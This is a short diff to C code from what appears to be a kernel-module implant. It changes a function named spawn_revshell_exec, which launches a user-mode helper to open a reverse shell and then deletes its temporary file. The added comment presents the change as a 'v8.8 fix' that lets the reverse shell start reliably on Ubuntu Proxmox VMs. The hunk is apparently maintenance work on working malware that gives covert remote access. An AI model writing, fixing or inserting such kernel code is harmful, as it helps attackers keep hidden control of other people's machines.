@@ -224,7 +224,10 @@ notrace static void spawn_revshell_exec(void)
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
-        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
+        /* v8.8 fix: UMH_NO_WAIT silently fails on Ubuntu 6.8 Proxmox VMs.
+         * UMH_WAIT_EXEC blocks until exec starts (safe: spawn_revshell runs
+         * on system_wq which has its own worker, no deadlock with kmod_wq). */
+        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
 #endif
     }
 }
